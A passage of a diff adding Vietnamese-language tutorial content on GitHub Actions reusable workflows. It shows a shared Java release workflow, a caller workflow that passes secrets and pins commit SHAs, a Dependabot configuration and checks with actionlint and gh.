+                  description: "Token or credentials for external Maven repo"
+                  required: true # Fail-fast ngay lúc parse workflow nếu caller quên truyền!
+
+          jobs:
+            verify-and-publish:
+              runs-on: ubuntu-22.04
+              environment: ${{ inputs.environment-name }}
+              permissions:
+                contents: read
+                packages: write
+              steps:
+                - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2
+                - uses: actions/setup-java@7a6d8a8234af8ebd26a97b0e220f47491c0472c1 # v4.6.0
+                  with:
+                    distribution: temurin
+                    java-version: ${{ inputs.java-version }}
+                - name: Build, test and deploy package
+                  env:
+                    MAVEN_PUBLISH_TOKEN: ${{ secrets.PUBLISH_TOKEN }}
+                    GITHUB_TOKEN: ${{ secrets.GITHUB_TOKEN }}
+                  run: ./mvnw -B clean verify deploy
+          ```
+
+          **2. Caller Workflow chuẩn ở cả Repository A và Repository B (cấp đủ `permissions` làm trần cho callee, truyền đủ `secrets` và ghim đúng commit SHA của bản phát hành `v1.2.0`):**
+
+          ```yaml
+          # Repo A & Repo B: .github/workflows/release.yml
+          name: Release Java Package
+
+          on:
+            push:
+              tags: ["v*"]
+
+          # Trần quyền bắt buộc tại Caller: phải >= quyền mà Reusable Workflow yêu cầu!
+          permissions:
+            contents: read
+            packages: write
+
+          jobs:
+            call-shared-release:
+              uses: example-org/ci-templates/.github/workflows/java-release.yml@3a4b5c6d7e8f901234567890abcdef1234567890 # v1.2.0
+              with:
+                java-version: "21"
+                environment-name: "maven-packages"
+              secrets:
+                PUBLISH_TOKEN: ${{ secrets.MAVEN_REPO_TOKEN }}
+          ```
+
+          **3. Đồng bộ phiên bản Reusable Workflow tự động qua các repo bằng `.github/dependabot.yml`:**
+
+          ```yaml
+          version: 2
+          updates:
+            - package-ecosystem: "github-actions"
+              directory: "/"
+              schedule:
+                interval: "weekly"
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Kiểm tra tĩnh hợp đồng `workflow_call` và sự đồng bộ giữa các repo:**
+
+          ```bash
+          actionlint .github/workflows/release.yml
+          # Kiểm tra trên toàn tổ chức xem repo nào đang trỏ reusable workflow lệch phiên bản hoặc dùng @main:
+          gh search code "example-org/ci-templates/.github/workflows/java-release.yml" --owner example-org
+          ```
+
+          - **Thực hành mở rộng:**
+            1. Thử xóa dòng `PUBLISH_TOKEN: ${{ secrets.MAVEN_REPO_TOKEN }}` khỏi Caller của Repo B rồi chạy thử: nhờ `required: true` trong hợp đồng `workflow_call`, GitHub từ chối ngay từ giây `0` thay vì chạy hết bước test rồi mới fail ở bước publish.
+            2. Tìm hiểu thêm giới hạn lồng nhau (nesting) của reusable workflows (hỗ trợ lồng tối đa 4 cấp, và tối đa 50 workflow calls trong một run) cùng lưu ý khi truyền `outputs` từ reusable workflow ngược về job kế tiếp của Caller (`needs.call-shared-release.outputs.*`).
         readmeRelated:
           anchorList: []
